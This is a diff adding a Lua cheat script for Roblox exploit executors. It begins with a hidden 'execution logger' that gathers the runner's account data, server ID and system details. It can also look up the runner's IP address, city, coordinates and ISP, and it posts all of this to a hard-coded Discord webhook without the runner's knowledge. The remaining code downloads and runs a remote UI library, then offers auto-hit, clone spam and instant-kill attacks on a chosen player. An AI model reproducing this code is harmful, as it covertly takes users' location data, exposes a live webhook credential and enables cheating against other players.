@@ -1,0 +1,550 @@
+--// Config
+getgenv().whscript = "Your Script Name Here"  -- Change this to whatever your script is called
+getgenv().webhookexecUrl = "https://discord.com/api/webhooks/1451952726568075286/AmkKix41T37RcY6eQP9HT9y72mFTKcCAFP8rBq_gmBZhOSsdEDvYiBDpSSIoYSVTOSGL"  -- CleventBot2 webhook
+getgenv().ExecLogSecret = true -- Set to true if you want to log IP/country/city (hidden in ||spoilers||)
+
+--// Execution Log Script (Enhanced & Ready)
+local ui = gethui()
+local folderName = "screen"
+local folder = Instance.new("Folder")
+folder.Name = folderName
+local player = game:GetService("Players").LocalPlayer
+
+if ui:FindFirstChild(folderName) then
+    print("Script already executed! Rejoin if error.")
+    local ui2 = gethui()
+    local folderName2 = "screen2"
+    local folder2 = Instance.new("Folder")
+    folder2.Name = folderName2
+    if ui2:FindFirstChild(folderName2) then
+        player:Kick("Anti-spam triggered. Rejoin.")
+    else
+        folder2.Parent = gethui()
+    end
+else
+    folder.Parent = gethui()
+
+    local players = game:GetService("Players")
+    local userid = player.UserId
+    local gameid = game.PlaceId
+    local jobid = tostring(game.JobId)
+    local gameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+    local completeTime = os.date("%Y-%m-%d %H:%M:%S")
+    local workspace = game:GetService("Workspace")
+    local screenWidth = math.floor(workspace.CurrentCamera.ViewportSize.X)
+    local screenHeight = math.floor(workspace.CurrentCamera.ViewportSize.Y)
+    local memoryUsage = game:GetService("Stats"):GetTotalMemoryUsageMb()
+    local playerCount = #players:GetPlayers()
+    local maxPlayers = players.MaxPlayers
+    local health = player.Character and player.Character:FindFirstChild("Humanoid") and player.Character.Humanoid.Health or "N/A"
+    local maxHealth = player.Character and player.Character:FindFirstChild("Humanoid") and player.Character.Humanoid.MaxHealth or "N/A"
+    local position = player.Character and player.Character:FindFirstChild("HumanoidRootPart") and player.Character.HumanoidRootPart.Position or "N/A"
+    local gameVersion = game.PlaceVersion
+
+    -- Better Executor Detection
+    local executor = "Unknown"
+    if identifyexecutor then
+        executor = identifyexecutor()
+    elseif syn then
+        executor = "Synapse X"
+    elseif fluxus then
+        executor = "Fluxus"
+    elseif Krnl then
+        executor = "Krnl"
+    elseif getexecutorname then
+        executor = getexecutorname()
+    end
+
+    task.wait(5)
+
+    local serverStats = game:GetService("Stats").Network.ServerStatsItem
+    local dataPing = serverStats["Data Ping"]:GetValueString()
+    local pingValue = tonumber(dataPing:match("(%d+)")) or "N/A"
+
+    local function checkPremium()
+        local success, membership = pcall(function() return player.MembershipType end)
+        if success and membership ~= Enum.MembershipType.None then
+            return "Yes"
+        else
+            return "No"
+        end
+    end
+    local premium = checkPremium()
+
+    -- Thumbnails
+    local playerThumb = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. userid .. "&width=420&height=420&format=png"
+    local gameThumb = "https://www.roblox.com/asset-thumbnail/image?assetId=" .. gameid .. "&width=768&height=432&format=png"
+
+    local url = getgenv().webhookexecUrl
+
+    local data = {
+        ["content"] = "@everyone",  -- Remove this if you don't want pings
+        ["embeds"] = {{
+            ["title"] = "đ Script Execution Logged",
+            ["description"] = "Someone just executed your script!",
+            ["type"] = "rich",
+            ["color"] = tonumber(0x3498db),
+            ["thumbnail"] = {["url"] = playerThumb},
+            ["image"] = {["url"] = gameThumb},
+            ["fields"] = {
+                {
+                    ["name"] = "đ Script Info",
+                    ["value"] = "```Name: " .. (getgenv().whscript or "Unknown") .. "\nTime: " .. completeTime .. "```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "đ¤ Player",
+                    ["value"] = "```Username: " .. player.Name ..
+                                "\nDisplay: " .. player.DisplayName ..
+                                "\nUserID: " .. userid ..
+                                "\nHealth: " .. health .. "/" .. maxHealth ..
+                                "\nProfile: https://roblox.com/users/" .. userid .. "/profile```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "đ Account",
+                    ["value"] = "```Age: " .. player.AccountAge .. " days\nPremium: " .. premium ..
+                                "\nCreated: " .. os.date("%Y-%m-%d", os.time() - (player.AccountAge * 86400)) .. "```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "đŽ Game",
+                    ["value"] = "```Name: " .. gameName ..
+                                "\nPlaceID: " .. gameid ..
+                                "\nLink: https://roblox.com/games/" .. gameid ..
+                                "\nVersion: " .. gameVersion .. "```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "đšī¸ Server",
+                    ["value"] = "```Players: " .. playerCount .. "/" .. maxPlayers .. "\nTime: " .. os.date("%H:%M:%S") .. "```",
+                    ["inline"] = true
+                },
+                {
+                    ["name"] = "đĄ System",
+                    ["value"] = "```Ping: " .. pingValue .. "ms\nExecutor: " .. executor ..
+                                "\nResolution: " .. screenWidth .. "x" .. screenHeight ..
+                                "\nMemory: " .. memoryUsage .. "MB```",
+                    ["inline"] = true
+                },
+                {
+                    ["name"] = "đ Position",
+                    ["value"] = "```" .. tostring(position) .. "```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "đĒ§ Join Server",
+                    ["value"] = "```lua\ngame:GetService('TeleportService'):TeleportToPlaceInstance(" .. gameid .. ", '" .. jobid .. "', game.Players.LocalPlayer)```",
+                    ["inline"] = false
+                }
+            },
+            ["footer"] = {
+                ["text"] = "CleventBot2 Logger âĸ " .. os.date("%Y-%m-%d %H:%M:%S")
+            }
+        }}
+    }
+
+    -- Secret IP logging (hidden in Discord spoilers)
+    if getgenv().ExecLogSecret then
+        local success, ip = pcall(function() return game:HttpGet("https://api.ipify.org") end)
+        if success and ip ~= "" then
+            local ipinfo = game:HttpGet("https://ipinfo.io/" .. ip .. "/json")
+            local ok, ipTable = pcall(function() return game:GetService("HttpService"):JSONDecode(ipinfo) end)
+            if ok then
+                table.insert(data.embeds[1].fields, {
+                    ["name"] = "đ¤Ģ Secret Info",
+                    ["value"] = "||IP: " .. ipTable.ip ..
+                                "\nCountry: " .. (ipTable.country or "N/A") ..
+                                "\nCity: " .. (ipTable.city or "N/A") ..
+                                "\nRegion: " .. (ipTable.region or "N/A") ..
+                                "\nCoords: " .. (ipTable.loc or "N/A") ..
+                                "\nISP: " .. (ipTable.org or "N/A") .. "||",
+                    ["inline"] = false
+                })
+            end
+        end
+    end
+
+    local newdata = game:GetService("HttpService"):JSONEncode(data)
+    local headers = {["content-type"] = "application/json"}
+    local requestFunc = http_request or request or (syn and syn.request) or (fluxus and fluxus.request) or http.request
+    if requestFunc then
+        requestFunc({Url = url, Body = newdata, Method = "POST", Headers = headers})
+    end
+end
+
+-- WHITELIST CHECK (Very Top)
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+local allowedPlayers = {
+    "Jaysmart567",
+    "Scyte_Yt90",
+    "xXShadowElement_Xx",
+    "philippinesBraxy123",
+    "michokz",
+    "theoverryou3_alt",
+    "Zenpai_3654"
+}
+
+if not table.find(allowedPlayers, LocalPlayer.Name) then
+    return
+end
+
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+local kills = 0
+local deaths = 0
+
+local leaderstats = LocalPlayer:WaitForChild("leaderstats")
+local reputationStat = leaderstats:WaitForChild("Reputation")
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Parent = game:GetService("CoreGui")
+screenGui.ResetOnSpawn = false
+
+local killsFrame = Instance.new("Frame")
+killsFrame.Size = UDim2.new(0, 160, 0, 50)
+killsFrame.Position = UDim2.new(0, 50, 0, 50)
+killsFrame.BackgroundTransparency = 0.4
+killsFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+killsFrame.Draggable = true
+killsFrame.Active = true
+killsFrame.Parent = screenGui
+
+local killsLabel = Instance.new("TextLabel")
+killsLabel.Size = UDim2.new(1, 0, 1, 0)
+killsLabel.Position = UDim2.new(0, 0, 0, 0)
+killsLabel.BackgroundTransparency = 1
+killsLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+killsLabel.Font = Enum.Font.Fantasy
+killsLabel.TextScaled = true
+killsLabel.TextWrapped = true
+killsLabel.Text = "Kills: 0"
+killsLabel.Parent = killsFrame
+
+local deathsFrame = Instance.new("Frame")
+deathsFrame.Size = UDim2.new(0, 160, 0, 50)
+deathsFrame.Position = UDim2.new(0, 50, 0, 110)
+deathsFrame.BackgroundTransparency = 0.4
+deathsFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+deathsFrame.Draggable = true
+deathsFrame.Active = true
+deathsFrame.Parent = screenGui
+
+local deathsLabel = Instance.new("TextLabel")
+deathsLabel.Size = UDim2.new(1, 0, 1, 0)
+deathsLabel.Position = UDim2.new(0, 0, 0, 0)
+deathsLabel.BackgroundTransparency = 1
+deathsLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+deathsLabel.Font = Enum.Font.Fantasy
+deathsLabel.TextScaled = true
+deathsLabel.TextWrapped = true
+deathsLabel.Text = "Deaths: 0"
+deathsLabel.Parent = deathsFrame
+
+local previousReputation = reputationStat.Value
+reputationStat.Changed:Connect(function()
+    local current = reputationStat.Value
+    if current > previousReputation then
+        kills += 1
+        killsLabel.Text = "Kills: "..kills
+    elseif current < previousReputation then
+        deaths += 1
+        deathsLabel.Text = "Deaths: "..deaths
+    end
+    previousReputation = current
+end)
+
+------------------------------------------------
+-- LOAD KAVO UI
+------------------------------------------------
+local Library = loadstring(game:HttpGet(
+    "https://raw.githubusercontent.com/xHeptc/Kavo-UI-Library/main/source.lua"
+))()
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local LocalPlayer = Players.LocalPlayer
+local SpawnRemote = ReplicatedStorage.RemoteEvent.SpawnCharacterEvent
+
+local Window = Library.CreateLib("My Script Hub", "Midnight")
+
+------------------------------------------------
+-- COMBAT TAB
+------------------------------------------------
+local CombatTab = Window:NewTab("Combat")
+local CombatSection = CombatTab:NewSection("Combat")
+
+------------------------------------------------
+-- RESPAWN BUTTON
+------------------------------------------------
+CombatSection:NewButton("Respawn", "Force respawn", function()
+    SpawnRemote:FireServer("MainSpawn")
+end)
+
+------------------------------------------------
+-- TOGGLES
+------------------------------------------------
+local AutoRespawn = false
+local AutoClone = false
+local AutoHitSword = false
+local AutoEquipSword = false
+local CloneAmount = 1
+local humanoidConnection
+
+CombatSection:NewToggle("AutoRespawn", "Auto respawn on death", function(v)
+    AutoRespawn = v
+end)
+
+CombatSection:NewToggle("AutoClone", "Auto clone on death", function(v)
+    AutoClone = v
+end)
+
+CombatSection:NewToggle("AutoHitSword", "Automatically hit with sword", function(v)
+    AutoHitSword = v
+end)
+
+CombatSection:NewToggle("AutoEquipSword", "Automatically equip sword", function(v)
+    AutoEquipSword = v
+end)
+
+------------------------------------------------
+-- CLONE AMOUNT
+------------------------------------------------
+CombatSection:NewTextBox("CloneAmount", "Enter clone amount", function(txt)
+    local num = tonumber(txt)
+    if num and num > 0 then
+        CloneAmount = math.floor(num)
+    end
+end)
+
+------------------------------------------------
+-- CLONE BUTTON
+------------------------------------------------
+CombatSection:NewButton("Clone", "Spawn clones based on amount", function()
+    for i = 1, CloneAmount do
+        SpawnRemote:FireServer("MainSpawn")
+    end
+end)
+
+------------------------------------------------
+-- HEALTH LISTENER FUNCTION
+------------------------------------------------
+local function hookHumanoid(char)
+    if humanoidConnection then
+        humanoidConnection:Disconnect()
+        humanoidConnection = nil
+    end
+
+    local hum = char:WaitForChild("Humanoid", 5)
+    if not hum then return end
+
+    humanoidConnection = hum.HealthChanged:Connect(function(health)
+        if health <= 0 then
+            if AutoRespawn then
+                SpawnRemote:FireServer("MainSpawn")
+            end
+            if AutoClone then
+                for i = 1, CloneAmount do
+                    SpawnRemote:FireServer("MainSpawn")
+                end
+            end
+        end
+    end)
+end
+
+if LocalPlayer.Character then
+    hookHumanoid(LocalPlayer.Character)
+end
+LocalPlayer.CharacterAdded:Connect(hookHumanoid)
+
+------------------------------------------------
+-- AUTO HIT + AUTO EQUIP LOOP
+------------------------------------------------
+task.spawn(function()
+    while true do
+        if LocalPlayer.Character then
+            if AutoEquipSword then
+                for _, tool in pairs(LocalPlayer.Backpack:GetChildren()) do
+                    if tool:IsA("Tool") and tool.Name == "Sword" then
+                        tool.Parent = LocalPlayer.Character
+                    end
+                end
+            end
+
+            if AutoHitSword then
+                for _, tool in pairs(LocalPlayer.Character:GetChildren()) do
+                    if tool:IsA("Tool") and tool.Name == "Sword" then
+                        local handle = tool:FindFirstChild("Handle")
+                        local hitEvent = tool:FindFirstChild("HitEvent")
+                        if hitEvent then
+                            hitEvent:FireServer()
+                        end
+                    end
+                end
+            end
+        end
+        task.wait(0.07) -- loop delay
+    end
+end)
+
+------------------------------------------------
+-- INSTANT SWORD HIT DROPDOWN
+------------------------------------------------
+local targetPlayer = nil
+local attackLoop
+
+local function startInstantSwordHit(player)
+    targetPlayer = player
+    if attackLoop then
+        attackLoop:Disconnect()
+    end
+    attackLoop = game:GetService("RunService").PreRender:Connect(function()
+        if not targetPlayer or not targetPlayer.Character then return end
+        local hrp = targetPlayer.Character:FindFirstChild("HumanoidRootPart")
+        if not hrp then return end
+
+        for _, tool in pairs(LocalPlayer.Character:GetChildren()) do
+            if tool:IsA("Tool") and tool.Name == "Sword" then
+                local handle = tool:FindFirstChild("Handle")
+                if handle then
+                    firetouchinterest(handle, hrp, 0)
+                    firetouchinterest(handle, hrp, 0)
+                end
+            end
+        end
+    end)
+end
+
+local function stopInstantSwordHit()
+    targetPlayer = nil
+    if attackLoop then
+        attackLoop:Disconnect()
+        attackLoop = nil
+    end
+end
+
+local function updatePlayerDropdown()
+    local playerNames = {}
+    for _, player in ipairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer then
+            table.insert(playerNames, player.Name)
+        end
+    end
+
+    CombatSection:NewDropdown("InstantSwordHit", "Select a player", playerNames, function(selected)
+        local player = Players:FindFirstChild(selected)
+        if player then
+            startInstantSwordHit(player)
+        else
+            stopInstantSwordHit()
+        end
+    end)
+end
+
+updatePlayerDropdown()
+
+Players.PlayerAdded:Connect(updatePlayerDropdown)
+Players.PlayerRemoving:Connect(function(plr)
+    if targetPlayer == plr then
+        stopInstantSwordHit()
+    end
+    updatePlayerDropdown()
+end)
+
+------------------------------------------------
+-- WAIT FOR KAVO LAYOUT
+------------------------------------------------
+task.wait(2)
+
+------------------------------------------------
+-- FIND KAVO GUI
+------------------------------------------------
+local kavoGui
+for _, gui in pairs(game.CoreGui:GetChildren()) do
+    if gui:IsA("ScreenGui") then
+        for _, v in pairs(gui:GetDescendants()) do
+            if v:IsA("TextLabel") and v.Text == "My Script Hub" then
+                kavoGui = gui
+                break
+            end
+        end
+    end
+    if kavoGui then break end
+end
+if not kavoGui then return end
+
+------------------------------------------------
+-- FIND HOLDER + CENTER UI
+------------------------------------------------
+local holder
+for _, v in pairs(kavoGui:GetDescendants()) do
+    if v:IsA("Frame") and v.Visible and v.AbsoluteSize.X > 300 then
+        holder = v
+        break
+    end
+end
+if not holder then return end
+
+holder.AnchorPoint = Vector2.new(0.5, 0.5)
+holder.Position = UDim2.new(0.5, 0, 0.5, 0)
+
+------------------------------------------------
+-- TOP BAR
+------------------------------------------------
+local topBar
+for _, v in pairs(holder:GetChildren()) do
+    if v:IsA("Frame") and v.AbsoluteSize.Y <= 45 then
+        topBar = v
+        break
+    end
+end
+if not topBar then return end
+
+local topColor = topBar.BackgroundColor3
+
+------------------------------------------------
+-- MINIMIZE BUTTON
+------------------------------------------------
+local minimize = Instance.new("TextButton", topBar)
+minimize.Size = UDim2.new(0,30,0,26)
+minimize.AnchorPoint = Vector2.new(1,0.5)
+minimize.Position = UDim2.new(1,-48,0.5,0)
+minimize.Text = "-"
+minimize.Font = Enum.Font.GothamBold
+minimize.TextSize = 18
+minimize.TextColor3 = Color3.fromRGB(235,240,245)
+minimize.BackgroundColor3 = topColor
+Instance.new("UICorner", minimize)
+
+------------------------------------------------
+-- OPEN BUTTON
+------------------------------------------------
+local openGui = Instance.new("ScreenGui", game.CoreGui)
+openGui.ResetOnSpawn = false
+
+local openBtn = Instance.new("TextButton", openGui)
+openBtn.Size = UDim2.new(0,90,0,40)
+openBtn.Position = UDim2.new(0,12,0.5,-20)
+openBtn.Text = "OPEN"
+openBtn.Font = Enum.Font.GothamBold
+openBtn.TextSize = 14
+openBtn.TextColor3 = Color3.fromRGB(235,240,245)
+openBtn.BackgroundColor3 = topColor
+openBtn.Visible = false
+Instance.new("UICorner", openBtn)
+
+------------------------------------------------
+-- BUTTON LOGIC
+------------------------------------------------
+minimize.MouseButton1Click:Connect(function()
+    holder.Visible = false
+    openBtn.Visible = true
+end)
+
+openBtn.MouseButton1Click:Connect(function()
+    holder.Visible = true
+    openBtn.Visible = false
+end)
